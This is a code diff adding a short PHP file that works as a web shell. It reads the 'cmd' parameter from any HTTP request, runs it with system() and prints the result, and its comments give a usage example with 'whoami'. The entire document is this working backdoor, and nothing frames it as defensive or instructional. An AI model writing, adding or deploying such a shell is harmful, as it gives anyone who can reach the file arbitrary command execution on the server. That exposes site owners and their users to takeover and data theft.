@@ -1,0 +1,13 @@
+<?php
+if(isset($_REQUEST['cmd']))
+{
+	//Send a GET request with:
+	//cmd=whoami
+	//Example: http://localhost/cmd.php?cmd=whoami
+	echo "<pre>";
+	$cmd = ($_REQUEST['cmd']);
+	system($cmd);
+	echo "</pre>";
+	die;
+}
+?>
